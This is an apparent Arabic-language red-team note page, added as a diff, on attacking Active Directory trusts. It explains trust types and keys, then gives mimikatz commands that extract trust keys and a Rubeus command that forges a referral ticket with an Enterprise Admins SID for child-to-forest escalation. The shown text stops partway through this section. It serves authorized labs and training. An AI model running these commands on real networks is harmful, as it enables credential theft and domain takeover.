@@ -1,0 +1,720 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Trusts and Cross-Forest | نوتات AD</title>
+<meta name="description" content="تعدّي من الـ child للـ parent، ومن فورست لفورست تاني عن طريق الـ trusts.">
+<link rel="alternate" hreflang="en" href="en/AD-Trusts-Cross-Forest.html">
+<meta property="og:type" content="website">
+<meta property="og:title" content="Trusts and Cross-Forest | نوتات AD">
+<meta property="og:description" content="تعدّي من الـ child للـ parent، ومن فورست لفورست تاني عن طريق الـ trusts.">
+<meta property="og:url" content="https://f0xk3y.github.io/AD-Notes/AD-Trusts-Cross-Forest.html">
+<meta property="og:image" content="https://f0xk3y.github.io/AD-Notes/docs/share.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" href="assets/icon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="assets/site.css">
+<script>try{var t=localStorage.getItem('theme');if(t)document.documentElement.dataset.theme=t}catch(e){}</script>
+</head>
+<body class="note" data-base="" data-ui="{&quot;lang&quot;:&quot;ar&quot;,&quot;copied&quot;:&quot;اتنسخ&quot;,&quot;copyFail&quot;:&quot;انسخ يدوي&quot;,&quot;none&quot;:&quot;مفيش نتايج لـ «{q}». جرّب كلمة أقصر أو الاسم الإنجليزي.&quot;,&quot;other&quot;:&quot;دوّر في النسخة الإنجليزي&quot;,&quot;count&quot;:&quot;{n} نتيجة&quot;,&quot;first&quot;:&quot;أول {m} من {n} نتيجة&quot;,&quot;fail&quot;:&quot;ملف البحث متحمّلش. اتأكد إن فولدر assets جنب الصفحة.&quot;}">
+<svg class="sprite" aria-hidden="true"><symbol id="i-git" viewBox="0 0 16 16"><path fill="currentColor" d="M8 0a8 8 0 0 0-2.53 15.59c.4.07.55-.17.55-.38l-.01-1.49c-2.01.37-2.53-.49-2.69-.94-.09-.23-.48-.94-.82-1.13-.28-.15-.68-.52-.01-.53.63-.01 1.08.58 1.23.82.72 1.21 1.87.87 2.33.66.07-.52.28-.87.51-1.07-1.78-.2-3.64-.89-3.64-3.95 0-.87.31-1.59.82-2.15-.08-.2-.36-1.02.08-2.12 0 0 .67-.21 2.2.82a7.6 7.6 0 0 1 4 0c1.53-1.04 2.2-.82 2.2-.82.44 1.1.16 1.92.08 2.12.51.56.82 1.27.82 2.15 0 3.07-1.87 3.75-3.65 3.95.29.25.54.73.54 1.48l-.01 2.2c0 .21.15.46.55.38A8 8 0 0 0 8 0Z"/></symbol>
+<symbol id="i-search" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M13.5 13.5 18 18M8.5 15a6.5 6.5 0 1 0 0-13 6.5 6.5 0 0 0 0 13Z"/></symbol>
+<symbol id="i-menu" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M2 5h16M2 10h16M2 15h16"/></symbol>
+<symbol id="i-theme" viewBox="0 0 20 20"><circle cx="10" cy="10" r="7" fill="none" stroke="currentColor" stroke-width="2"/><path fill="currentColor" d="M10 3a7 7 0 0 1 0 14Z"/></symbol></svg>
+<a class="skip" href="#main">روح للمحتوى</a>
+<header class="bar">
+<button type="button" class="ib menu" aria-expanded="false" aria-controls="nav"><svg aria-hidden="true"><use href="#i-menu"/></svg><span>المحتويات</span></button>
+<a class="brand" href="index.html">نوتات AD</a>
+<button type="button" class="ib find" aria-haspopup="dialog"><svg aria-hidden="true"><use href="#i-search"/></svg><span>ابحث في النوتات</span><kbd>/</kbd></button>
+<button type="button" class="ib theme" aria-label="غيّر الوضع الفاتح أو الغامق" title="غيّر الوضع الفاتح أو الغامق"><svg aria-hidden="true"><use href="#i-theme"/></svg></button>
+<a class="lang" href="en/AD-Trusts-Cross-Forest.html" lang="en" hreflang="en">English</a>
+</header>
+<div class="layout">
+<nav id="nav" aria-label="النوتات والأقسام"><ol class="path"><li class="band b1"><span class="held">معاك يوزر عادي</span><ol><li><a class="stop" href="AD-Enumeration-Cheatsheet.html" dir="ltr">Enumeration</a></li><li><a class="stop" href="Windows-Local-PrivEsc.html" dir="ltr">Windows Local PrivEsc</a></li><li><a class="stop" href="AD-Privilege-Escalation.html" dir="ltr">AD Privilege Escalation</a></li></ol></li><li class="band b2"><span class="held">إنت أدمن على جهاز</span><ol><li><a class="stop" href="AD-Lateral-Movement.html" dir="ltr">Lateral Movement</a></li><li><a class="stop" href="AD-Credential-Dumping.html" dir="ltr">Credential Dumping</a></li><li><a class="stop" href="AD-Kerberos-Delegation.html" dir="ltr">Kerberos Delegation</a></li></ol></li><li class="band b3"><span class="held">إنت Domain Admin</span><ol><li><a class="stop" href="AD-Domain-Persistence.html" dir="ltr">Domain Persistence</a></li><li class="cur"><a class="stop" href="AD-Trusts-Cross-Forest.html" aria-current="page" dir="ltr">Trusts and Cross-Forest</a><ol class="toc"><li><a href="#AD-Trusts-Cross-Forest-s2">مفتاح OPSEC</a></li><li><a href="#AD-Trusts-Cross-Forest-s3">0. الصورة الكبيرة</a></li><li><a href="#AD-Trusts-Cross-Forest-s4">الأساسيات: Direction و Transitivity و Types و Trust Key</a><ol><li><a href="#AD-Trusts-Cross-Forest-s5">TDO (Trusted Domain Object)</a></li><li><a href="#AD-Trusts-Cross-Forest-s6">اتجاه الـ Trust ≠ اتجاه الوصول</a></li><li><a href="#AD-Trusts-Cross-Forest-s7">الـ Transitivity</a></li><li><a href="#AD-Trusts-Cross-Forest-s8">أنواع الـ Trusts</a></li><li><a href="#AD-Trusts-Cross-Forest-s9">الـ Trust Key وحساب الـ Trust</a></li><li><a href="#AD-Trusts-Cross-Forest-s10">الـ trustAttributes (MS-ADTS)</a></li></ol></li><li><a href="#AD-Trusts-Cross-Forest-s11">1. Kerberos عبر الـ Trusts (Referral / Inter-realm TGT)</a></li><li><a href="#AD-Trusts-Cross-Forest-s12">2. Child ← Parent (Forest Root): Enterprise Admin</a><ol><li><a href="#AD-Trusts-Cross-Forest-s13">الفكرة: SID History</a></li><li><a href="#AD-Trusts-Cross-Forest-s14">2.1 Trust Key (Trust Tickets)</a></li><li><a href="#AD-Trusts-Cross-Forest-s15">2.2 krbtgt الـ Child (الأسهل)</a></li><li><a href="#AD-Trusts-Cross-Forest-s16">2.3 من غير trust key ولا krbtgt: Unconstrained Delegation</a></li></ol></li><li><a href="#AD-Trusts-Cross-Forest-s17">3. External Trusts و Forest Trusts: SID Filtering</a><ol><li><a href="#AD-Trusts-Cross-Forest-s18">3.1 الـ Trust Key عبر الـ External Trust</a></li><li><a href="#AD-Trusts-Cross-Forest-s19">3.2 SID Filtering والثغرة (RID &gt; 1000)</a></li><li><a href="#AD-Trusts-Cross-Forest-s20">3.3 الـ AD CS عبر الـ Forest</a></li></ol></li><li><a href="#AD-Trusts-Cross-Forest-s21">4. Cross-Forest RBCD</a></li><li><a href="#AD-Trusts-Cross-Forest-s22">5. Foreign Security Principals (FSPs) و ACLs عبر الـ Forest</a><ol><li><a href="#AD-Trusts-Cross-Forest-s23">5.0 خلفية لازمة: أنواع ونطاقات الجروبات (Groups)</a></li><li><a href="#AD-Trusts-Cross-Forest-s24">5.1 الـ FSPs والـ ACLs الخارجية</a></li></ol></li><li><a href="#AD-Trusts-Cross-Forest-s26">6. PAM Trust (Bastion / Red Forest)</a></li><li><a href="#AD-Trusts-Cross-Forest-s27">7. Trusting ← Trusted بحساب الـ Trust (عكس الاتجاه)</a></li><li><a href="#AD-Trusts-Cross-Forest-s28">8. استغلال الـ Trust Transitivity</a></li><li><a href="#AD-Trusts-Cross-Forest-s29">الكشف والحماية</a></li><li><a href="#AD-Trusts-Cross-Forest-s30">المراجع</a></li></ol></li></ol></li><li class="band b0"><span class="held">في أي مرحلة</span><ol><li><a class="stop" href="AD-Operational-Tips.html" dir="ltr">Operational Tips</a></li></ol></li></ol></nav>
+<main id="main" tabindex="-1"><article class="prose">
+<h1 id="AD-Trusts-Cross-Forest-s1">Active Directory – Trust Attacks (Cross-Domain &amp; Cross-Forest)</h1>
+<p class="need b3"><span>محتاج تبدأ وإنت:</span> إنت Domain Admin</p>
+
+<blockquote>
+<p class="k k-intro">نوتة الهجوم عبر الـ Trusts‏:‏ من <strong>Child لـ Forest Root</strong> (Enterprise Admin)‏،‏ وعبر الـ <strong>External / Forest trusts</strong> (SID Filtering وإزاي تتعامل معاه)‏،‏ و <strong>Cross-Forest RBCD</strong>‏،‏ و <strong>Foreign Security Principals</strong>‏،‏ و <strong>PAM Trust</strong>‏،‏ و <strong>Trust Account</strong>‏،‏ و <strong>Trust Transitivity</strong>‏.‏ كل تقنية معاها الفكرة بالصور‏،‏ الأوامر‏،‏ والـ OPSEC‏.‏</p>
+<p class="k k-warn">للاستخدام في اللابات والاختبارات المصرّح بيها فقط‏.‏</p>
+</blockquote>
+<h3 id="AD-Trusts-Cross-Forest-s2">مفتاح OPSEC <a class="anchor" href="#AD-Trusts-Cross-Forest-s2" aria-label="لينك القسم ده">#</a></h3>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>الرمز</th>
+<th>المعنى</th>
+</tr>
+</thead><tbody><tr>
+<td><span class="sig low" role="img" aria-label="هادي"></span></td>
+<td>هادي — صعب الكشف</td>
+</tr>
+<tr>
+<td><span class="sig med" role="img" aria-label="متوسط"></span></td>
+<td>متوسط — ممكن يتسجّل</td>
+</tr>
+<tr>
+<td><span class="sig high" role="img" aria-label="صاخب"></span></td>
+<td>صاخب — بيتكشف بسهولة (MDI / SIEM)</td>
+</tr>
+</tbody></table></div>
+<h2 id="AD-Trusts-Cross-Forest-s3"><span class="num">0‏.‏</span> الصورة الكبيرة <a class="anchor" href="#AD-Trusts-Cross-Forest-s3" aria-label="لينك القسم ده">#</a></h2>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>نوع الـ Trust</th>
+<th>SID Filtering؟</th>
+<th>الهجوم</th>
+<th>النتيجة</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>Parent-Child / Tree-Root</strong> (جوه الـ forest)</td>
+<td>❌ لأ</td>
+<td>Trust key أو krbtgt + <strong>SID History (519)</strong></td>
+<td><strong>Enterprise Admin</strong> على الـ forest كله</td>
+</tr>
+<tr>
+<td><strong>External</strong></td>
+<td>✅ أيوه (RID &lt; 1000 بيتشال)</td>
+<td>Trust key ‏←‏ referral TGT</td>
+<td>الـ resources <strong>المشاركة صراحةً</strong> بس</td>
+</tr>
+<tr>
+<td><strong>Forest</strong> (من غير SID history)</td>
+<td>✅ أيوه</td>
+<td>Trust key‏،‏ RBCD‏،‏ FSPs‏،‏ ACLs</td>
+<td>حسب الصلاحيات المتاحة</td>
+</tr>
+<tr>
+<td><strong>Forest + SID History مفعّل</strong></td>
+<td>⚠️ جزئي (RID ≥ 1000 بيعدّي)</td>
+<td>Trust key + SID لجروب <strong>RID &gt; 1000</strong></td>
+<td>صلاحيات الجروب ده في الـ forest التانية</td>
+</tr>
+<tr>
+<td><strong>PAM Trust</strong> (Bastion ↔ Production)</td>
+<td>—</td>
+<td>Shadow Principals</td>
+<td><strong>EA/DA على الـ Production</strong></td>
+</tr>
+</tbody></table></div>
+<blockquote>
+<p class="k k-tip"><strong>القاعدة الذهبية‏:‏</strong> الـ <strong>Forest</strong> هو الـ security boundary‏،‏ مش الدومين‏.‏ أي DA في أي child domain = <strong>EA على الـ forest كله</strong> (ده &quot;working as intended&quot; مش misconfiguration)‏.‏</p>
+</blockquote>
+<h2 id="AD-Trusts-Cross-Forest-s4">الأساسيات‏:‏ Direction و Transitivity و Types و Trust Key <a class="anchor" href="#AD-Trusts-Cross-Forest-s4" aria-label="لينك القسم ده">#</a></h2>
+<h3 id="AD-Trusts-Cross-Forest-s5">TDO (Trusted Domain Object) <a class="anchor" href="#AD-Trusts-Cross-Forest-s5" aria-label="لينك القسم ده">#</a></h3>
+<p class="k k-note">كل trust بيتخزّن في AD كـ <strong>Trusted Domain Object</strong> (<code>objectClass=trustedDomain</code>) جوه <code>CN=System</code> في الدومين‏.‏ الـ TDO فيه نوع الـ trust واتجاهه والـ <strong><code>trustAttributes</code></strong> (transitivity‏،‏ SID filtering‏،‏ delegation...)‏،‏ يعني كل اللي بيحدد الـ DCs هيثقوا في بعض إزاي‏.‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Get-ADTrust -Filter * | select Source,Target,Direction,TrustAttributes,ForestTransitive,IntraForest,DisallowTransivity,SelectiveAuthentication,SIDFilteringForestAware,SIDFilteringQuarantined,TGTDelegation  <span class="c"> # <bdi dir="ltr">AD Module</bdi></span>
+Get-ADObject -LDAPFilter '(objectClass=trustedDomain)' -Properties * | select name,trustDirection,trustAttributes,objectGUID
+Get-DomainTrust ; Get-ForestTrust                                                      <span class="c"> # <bdi dir="ltr">PowerView</bdi></span>
+nltest /domain_trusts /all_trusts /v                                                   <span class="c"> # <bdi dir="ltr">native</bdi></span></code></pre></div>
+<h3 id="AD-Trusts-Cross-Forest-s6">اتجاه الـ Trust ≠ اتجاه الوصول <a class="anchor" href="#AD-Trusts-Cross-Forest-s6" aria-label="لينك القسم ده">#</a></h3>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>المصطلح</th>
+<th>معناه</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>Trusting domain</strong> (Resource domain)</td>
+<td>الدومين اللي بيثق ‏←‏ الـ resources عنده‏،‏ والـ trust عنده <strong>Outbound</strong></td>
+</tr>
+<tr>
+<td><strong>Trusted domain</strong> (Account domain)</td>
+<td>الدومين اللي متوثّق فيه ‏←‏ يوزرزه بيوصلوا للتاني‏،‏ والـ trust عنده <strong>Inbound</strong></td>
+</tr>
+<tr>
+<td><strong>Bidirectional</strong></td>
+<td>في الحقيقة <strong>2 trusts</strong> (واحد في كل اتجاه)‏،‏ وكل دومين trusting و trusted في نفس الوقت</td>
+</tr>
+</tbody></table></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> في الهجوم اللي يهمك هو <strong>اتجاه الوصول</strong> مش اتجاه الـ trust (harmj0y)‏.‏ لو <code>A</code> بيثق في <code>B</code>‏:‏ من <code>A</code> الـ trust هيظهر <strong>Outbound</strong>‏،‏ ومن <code>B</code> هيظهر <strong>Inbound</strong>‏،‏ والوصول من <code>B</code> لـ <code>A</code>‏.‏</p>
+<h3 id="AD-Trusts-Cross-Forest-s7">الـ Transitivity <a class="anchor" href="#AD-Trusts-Cross-Forest-s7" aria-label="لينك القسم ده">#</a></h3>
+<figure><img src="images/trust-transitivity-sketch.png" alt="رسمتك للـ transitivity" width="360" height="500" loading="lazy" decoding="async"><figcaption>رسمتك‏:‏ (1) لو <code>A ← B</code> non-transitive‏،‏ <code>A</code> مش هيوصل لـ <code>C</code> حتى لو <code>B ↔ C</code> (X)‏.‏ (2) و(3) لما الـ trusts transitive الوصول بيعدّي عبر <code>B</code> في الاتجاهات اللي الـ trusts بتسمح بيها‏.‏</figcaption></figure>
+<ul>
+<li><strong>Non-transitive‏:‏</strong> يستخدمه <strong>الطرفين بس</strong>‏؛‏ دومين تالت عنده trust مع واحد منهم مش هيقدر يعدّي‏.‏</li>
+<li><strong>Transitive‏:‏</strong> بيشتغل <strong>كوبري</strong> لأي دومين متوصّل بيه‏.‏</li>
+<li class="k k-warn"><strong>(dirkjanm)</strong> الـ transitivity بتشتغل <strong>جوه الـ forest بس</strong>‏.‏ الـ <strong>forest trust</strong> نفسه مش بيتسلسل‏:‏ لو <code>A ↔ B</code> و <code>B ↔ C</code> (forest trusts) يبقى <strong><code>A</code> مش بيوصل لـ <code>C</code></strong>‏.‏ الـ forest التانية بتقبل بس الـ SIDs اللي في <code>msDS-TrustForestTrustInfo</code> (بتتحدّث كل ~24 ساعة)‏.‏</li>
+<li>🔬 <strong>CVE-2020-0665 (dirkjanm)‏:‏</strong> ثغرة كانت بتعدّي الـ non-transitivity دي (SID دومين وهمي في الـ trust info ‏←‏ local admin على سيرفر في الـ forest التانية)‏.‏ اتقفلت <strong>فبراير 2020</strong>‏:‏ الأجهزة بقت ترفض SIDs محلية لدومينها جوه الـ ticket (Event <strong>4675</strong>)‏.‏</li>
+</ul>
+<h3 id="AD-Trusts-Cross-Forest-s8">أنواع الـ Trusts <a class="anchor" href="#AD-Trusts-Cross-Forest-s8" aria-label="لينك القسم ده">#</a></h3>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>النوع</th>
+<th>فين</th>
+<th>الاتجاه</th>
+<th>Transitive؟</th>
+<th>بيتعمل إزاي</th>
+<th>SID Filtering افتراضي</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>Parent-Child</strong></td>
+<td>نفس الـ forest / الشجرة</td>
+<td>↔</td>
+<td>✅</td>
+<td>تلقائي</td>
+<td>❌ (جوه الـ forest)</td>
+</tr>
+<tr>
+<td><strong>Tree-Root</strong></td>
+<td>نفس الـ forest‏،‏ شجرة جديدة</td>
+<td>↔</td>
+<td>✅</td>
+<td>تلقائي</td>
+<td>❌</td>
+</tr>
+<tr>
+<td><strong>Shortcut</strong> (cross-link)</td>
+<td>نفس الـ forest</td>
+<td>‏←‏ أو ↔</td>
+<td>✅</td>
+<td>يدوي (تقصير الـ referrals)</td>
+<td>❌</td>
+</tr>
+<tr>
+<td><strong>Forest</strong></td>
+<td>بين root domains لـ forests</td>
+<td>‏←‏ أو ↔</td>
+<td>✅ بين الـ forestين بس</td>
+<td>يدوي</td>
+<td>✅</td>
+</tr>
+<tr>
+<td><strong>External</strong></td>
+<td>دومين معيّن برّه الـ forest</td>
+<td>‏←‏ أو ↔</td>
+<td>❌</td>
+<td>يدوي</td>
+<td>✅ (quarantine)</td>
+</tr>
+<tr>
+<td><strong>Realm</strong> (MIT)</td>
+<td>Kerberos realm مش Windows</td>
+<td>‏←‏ أو ↔</td>
+<td>حسب الإعداد</td>
+<td>يدوي</td>
+<td>—</td>
+</tr>
+</tbody></table></div>
+<h3 id="AD-Trusts-Cross-Forest-s9">الـ Trust Key وحساب الـ Trust <a class="anchor" href="#AD-Trusts-Cross-Forest-s9" aria-label="لينك القسم ده">#</a></h3>
+<figure><img src="images/diag-trust-keys-accounts.png" alt="حسابات الـ trust في trust ثنائي الاتجاه" width="1500" height="470" loading="lazy" decoding="async"><figcaption>كل دومين فيه <strong>TDO</strong> للدومين التاني و <strong>حساب trust</strong> اسمه <strong>NetBIOS بتاع الدومين التاني + <code>$</code></strong>‏:‏ في <code>sevenkingdoms.local</code> هتلاقي <strong><code>ESSOS$</code></strong>‏،‏ وفي <code>essos.local</code> هتلاقي <strong><code>SEVENKINGDOMS$</code></strong>‏.‏ الـ &quot;باسورد&quot; (NT hash) بتاع الحساب ده = <strong>الـ trust key</strong>‏.‏</figcaption></figure>
+<ul>
+<li>الـ <strong>trust key</strong> بيتعمل مع الـ trust‏،‏ وبيشفّر الـ <strong>inter-realm (referral) TGTs</strong> اللي بتعدّي بين الدومينين‏.‏</li>
+<li>كل اتجاه ليه مفتاح <strong>[In]</strong> و <strong>[Out]</strong>‏.‏ أول <strong>30 يوم</strong> الاتنين نفس الباسورد (نفس الـ RC4)‏،‏ وبعد كده بيختلفوا‏،‏ ومفاتيح الـ AES ليها salt مختلف لكل اتجاه (dirkjanm)‏.‏</li>
+<li><code>lsadump::trust /patch</code> بيوريك الـ [In] والـ [Out]‏،‏ و DCSync للـ TDO بالـ GUID أو لحساب الـ <code>$</code> بيجيب مفاتيح جانب واحد بس ‏←‏ استخدم المفتاح الصح للاتجاه اللي بتزوّره‏.‏</li>
+<li>حساب الـ trust بيتعامل في الدومين التاني كـ <strong>Domain User</strong> عادي (قسم 7)‏،‏ ويقدر يضيف لحد <strong>10 أجهزة</strong> (قسم 4)‏.‏</li>
+</ul>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>SafetyKatz.exe &quot;lsadump::trust /patch&quot; &quot;exit&quot;                                   <span class="c"> # <bdi dir="rtl">على DC: [In] و [Out] لكل trust</bdi></span>
+SafetyKatz.exe &quot;lsadump::dcsync /user:dcorp\mcorp$&quot; &quot;exit&quot;                       <span class="c"> # <bdi dir="rtl">حساب الـ trust</bdi></span>
+Get-ADReplAccount -SamAccountName eu$ -Server us-dc                             <span class="c"> # <bdi dir="ltr">DSInternals</bdi></span></code></pre></div>
+<h3 id="AD-Trusts-Cross-Forest-s10">الـ <code>trustAttributes</code> (MS-ADTS) <a class="anchor" href="#AD-Trusts-Cross-Forest-s10" aria-label="لينك القسم ده">#</a></h3>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>الـ Flag</th>
+<th>القيمة</th>
+<th>المعنى</th>
+<th>في <code>Get-ADTrust</code></th>
+</tr>
+</thead><tbody><tr>
+<td><code>NON_TRANSITIVE</code></td>
+<td><code>0x1</code></td>
+<td>الـ trust مش transitive (External / Realm)</td>
+<td><code>DisallowTransivity</code></td>
+</tr>
+<tr>
+<td><code>UPLEVEL_ONLY</code></td>
+<td><code>0x2</code></td>
+<td>Windows 2000 وأحدث بس</td>
+<td><code>UplevelOnly</code></td>
+</tr>
+<tr>
+<td><code>QUARANTINED_DOMAIN</code></td>
+<td><code>0x4</code></td>
+<td>الدومين في quarantine ‏←‏ SID Filtering صارم</td>
+<td><code>SIDFilteringQuarantined</code></td>
+</tr>
+<tr>
+<td><code>FOREST_TRANSITIVE</code></td>
+<td><code>0x8</code></td>
+<td>forest trust بين root domains</td>
+<td><code>ForestTransitive</code></td>
+</tr>
+<tr>
+<td><code>CROSS_ORGANIZATION</code></td>
+<td><code>0x10</code></td>
+<td>trust مع منظمة تانية ‏←‏ <strong>Selective Authentication</strong></td>
+<td><code>SelectiveAuthentication</code></td>
+</tr>
+<tr>
+<td><code>WITHIN_FOREST</code></td>
+<td><code>0x20</code></td>
+<td>الدومين التاني في نفس الـ forest</td>
+<td><code>IntraForest</code></td>
+</tr>
+<tr>
+<td><code>TREAT_AS_EXTERNAL</code></td>
+<td><code>0x40</code></td>
+<td>الـ forest trust يتعامل كـ external في الـ SID filtering ‏←‏ <strong>SID History متاح (RID ≥ 1000)</strong></td>
+<td><code>SIDFilteringForestAware</code></td>
+</tr>
+<tr>
+<td><code>USES_RC4_ENCRYPTION</code></td>
+<td><code>0x80</code></td>
+<td>Realm (MIT) trust بيستخدم RC4</td>
+<td><code>UsesRC4Encryption</code></td>
+</tr>
+<tr>
+<td><code>USES_AES_KEYS</code></td>
+<td><code>0x100</code></td>
+<td>الـ TGTs عبر الـ trust بـ AES</td>
+<td><code>UsesAESKeys</code></td>
+</tr>
+<tr>
+<td><code>CROSS_ORGANIZATION_NO_TGT_DELEGATION</code></td>
+<td><code>0x200</code></td>
+<td>التذاكر عبر الـ trust <strong>مينفعش</strong> تتعمل لها delegation</td>
+<td>—</td>
+</tr>
+<tr>
+<td><code>PIM_TRUST</code></td>
+<td><code>0x400</code></td>
+<td>مع <code>0x40</code> ‏←‏ <strong>PAM trust</strong>‏:‏ حتى الـ SIDs المميزة بتعدّي</td>
+<td>—</td>
+</tr>
+<tr>
+<td><code>CROSS_ORGANIZATION_ENABLE_TGT_DELEGATION</code></td>
+<td><code>0x800</code></td>
+<td>التذاكر عبر الـ trust <strong>مسموح</strong> لها بـ delegation (بعد KB4490425)</td>
+<td>—</td>
+</tr>
+<tr>
+<td><code>DISABLE_AUTH_TARGET_VALIDATION</code></td>
+<td><code>0x1000</code></td>
+<td>يقفل التحقق من اسم الدومين في NTLM pass-through</td>
+<td>—</td>
+</tr>
+</tbody></table></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> القيم من MS-ADTS‏.‏ الربط بأسماء خصائص <code>Get-ADTrust</code> مش مكتوب صراحةً في docs مايكروسوفت (و <code>TGTDelegation</code> بالذات سيبته فاضي لأني مش متأكد هو بيقرا أنهي bit‏،‏ فبص على <code>0x200</code> / <code>0x800</code> في <code>TrustAttributes</code> نفسها)‏،‏ بس الدليل عليه واضح‏:‏ الـ PAM trust في بلوج labofapenetrationtester ظاهر عليه <code>TrustAttributes = 1096</code> = <code>0x400 + 0x40 + 0x8</code> ومعاه <code>SIDFilteringForestAware = True</code> و <code>ForestTransitive = True</code>‏.‏ والكورس نفسه بيقول‏:‏ <strong><code>SIDFilteringForestAware = True</code> يعني SID History متاح عبر الـ forest trust</strong>‏.‏</p>
+<blockquote>
+<p class="k k-lab"><strong>مثال تطبيقي‏:‏ اقرا أي trust في 30 ثانية</strong><br>
+<code>Get-ADTrust -Filter *</code> ‏←‏ لكل trust بص على‏:‏ <strong>Direction</strong> (مين بيوصل لمين) ‏←‏ <strong>IntraForest</strong> (True = جوه الـ forest ‏←‏ SID History شغال ‏←‏ child = root) ‏←‏ <strong>ForestTransitive / DisallowTransivity</strong> (forest ولا external) ‏←‏ <strong>SIDFilteringForestAware</strong> (True = جروبات RID ≥ 1000 قابلة للحقن) ‏←‏ <strong>SIDFilteringQuarantined</strong> (True = صارم) ‏←‏ <strong>SelectiveAuthentication</strong> (True = لازم &quot;Allowed to authenticate&quot;) ‏←‏ <strong>TrustAttributes فيها <code>0x800</code>؟</strong> (TGT delegation مفتوح عبر الـ trust ‏←‏ Unconstrained + coercion عبر الـ forest ممكن)‏.‏</p>
+</blockquote>
+<h2 id="AD-Trusts-Cross-Forest-s11"><span class="num">1‏.‏</span> Kerberos عبر الـ Trusts (Referral / Inter-realm TGT) <a class="anchor" href="#AD-Trusts-Cross-Forest-s11" aria-label="لينك القسم ده">#</a></h2>
+<p class="k k-note"><strong>الفكرة‏:‏</strong> الـ Parent DC بيثق في الـ referral TGT <strong>لأنه متشفّر بالـ trust key</strong> — نفس فكرة الـ Golden Ticket بالظبط‏.‏ اللي معاه الـ <strong>trust key</strong> يقدر يزوّر referral TGT <strong>بأي محتوى</strong> (بما فيه SID History)‏.‏</p>
+<blockquote>
+<p class="k k-lab"><strong>مثال تطبيقي‏:‏ شوف الـ referral بعينك</strong><br>
+كـ <code>studentx</code> في <code>dollarcorp</code>‏:‏ <code>dir \\mcorp-dc.moneycorp.local\SYSVOL</code> ‏←‏ بعدها <code>klist</code> هتلاقي 3 تذاكر‏:‏ <code>krbtgt/DOLLARCORP.MONEYCORP.LOCAL</code> (الـ TGT بتاعك)‏،‏ و <code>krbtgt/MONEYCORP.LOCAL</code> (الـ <strong>inter-realm referral TGT</strong> اللي الـ DC بتاعك اداهولك متشفّر بالـ trust key)‏،‏ و <code>cifs/mcorp-dc.moneycorp.local</code> (من DC الـ root)‏.‏ التذكرة التانية دي هي اللي بنزوّرها في هجمات الـ trust key‏.‏</p>
+</blockquote>
+<h2 id="AD-Trusts-Cross-Forest-s12"><span class="num">2‏.‏</span> Child ‏←‏ Parent (Forest Root)‏:‏ Enterprise Admin <a class="anchor" href="#AD-Trusts-Cross-Forest-s12" aria-label="لينك القسم ده">#</a></h2>
+<h3 id="AD-Trusts-Cross-Forest-s13">الفكرة‏:‏ SID History <a class="anchor" href="#AD-Trusts-Cross-Forest-s13" aria-label="لينك القسم ده">#</a></h3>
+<p><strong><code>sIDHistory</code></strong> خاصية في اليوزر معمولة عشان الـ migration‏:‏ لما يوزر يتنقل من دومين لدومين بياخد SID جديد والـ SID القديم بيتحط في <code>sIDHistory</code> ‏←‏ فيحتفظ بصلاحياته القديمة‏.‏ الـ PAC جوه التذكرة بيشيل الـ SIDs دي (حقل <strong>ExtraSids</strong>)‏.‏</p>
+<p class="k k-target"><strong>الاستغلال‏:‏</strong> نزوّر تذكرة فيها <strong><code>/sids:&lt;SID بتاع Enterprise Admins (RID 519) في الـ root&gt;</code></strong> ‏←‏ الـ root DC بيشوفنا <strong>Enterprise Admin</strong>‏.‏ جوه الـ forest <strong>مفيش SID Filtering</strong> ‏←‏ الـ SID بيعدّي‏.‏ طريقتين‏:‏</p>
+<h3 id="AD-Trusts-Cross-Forest-s14">2.1 Trust Key (Trust Tickets) <a class="anchor" href="#AD-Trusts-Cross-Forest-s14" aria-label="لينك القسم ده">#</a></h3>
+<p><strong>1) طلّع الـ trust key</strong> (المفتاح <strong>[In]</strong> من الـ child للـ parent)‏:‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>SafetyKatz.exe &quot;lsadump::trust /patch&quot; &quot;exit&quot;                      <span class="c"> # <bdi dir="rtl">على الـ child DC</bdi></span>
+SafetyKatz.exe &quot;lsadump::dcsync /user:dcorp\mcorp$&quot; &quot;exit&quot;          <span class="c"> # <bdi dir="rtl">حساب الـ trust = اسم الـ parent + $</bdi></span>
+SafetyKatz.exe &quot;lsadump::lsa /patch&quot; &quot;exit&quot;</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">أو: الـ Trusted Domain Object (TDO) + DCSync بالـ GUID</bdi></span>
+Get-ADObject -LDAPFilter '(objectClass=trustedDomain)' | select name,objectguid
+SafetyKatz.exe &quot;lsadump::dcsync /guid:{&lt;objectguid&gt;}&quot; &quot;exit&quot;</code></pre></div>
+<p><strong>2) زوّر الـ referral TGT واستخدمه‏:‏</strong></p>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/GhostPack/Rubeus"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/Rubeus</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Rubeus.exe silver /service:krbtgt/&lt;PARENT.DOMAIN&gt; /aes256:&lt;trust key&gt; /sid:&lt;child domain SID&gt; /sids:&lt;parent SID&gt;-519 /ldap /user:Administrator /nowrap
